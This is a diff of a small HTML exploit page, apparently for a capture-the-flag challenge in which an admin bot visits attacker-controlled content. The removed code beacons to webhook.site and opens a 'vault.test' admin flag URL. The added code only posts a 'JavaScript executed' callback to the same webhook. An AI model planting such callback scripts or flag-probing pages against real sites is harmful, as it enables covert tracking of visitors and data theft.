@@ -1,4 +1,3 @@
-
 <!DOCTYPE html>
 <html>
 <head>
@@ -9,35 +8,17 @@
   <script>
     document.title = "DONE";
 
-    const TARGET =
-      "http://vault.test:8890/admin/flag?prefix=";
+    const webhook =
+      "https://webhook.site/68c5d45b-11db-4a5c-9e4d-84a4227bce78";
 
-    const PREFIX = "";
-
-    async function run() {
-      try {
-        await fetch(
-          "https://webhook.site/68c5d45b-11db-4a5c-9e4d-84a4227bce78",
-          {
-            method: "POST",
-            mode: "no-cors",
-            headers: {
-              "Content-Type": "text/plain"
-            },
-            body: "BOT VISITED GITHUB PAGE"
-          }
-        );
-      } catch (e) {
-        console.log("Webhook error:", e);
-      }
-
-      window.open(
-        TARGET + encodeURIComponent(PREFIX),
-        "_blank"
-      );
-    }
-
-    run();
+    fetch(webhook, {
+      method: "POST",
+      mode: "no-cors",
+      headers: {
+        "Content-Type": "text/plain"
+      },
+      body: "BOT JAVASCRIPT EXECUTED"
+    }).catch(console.error);
   </script>
 </body>
 </html>
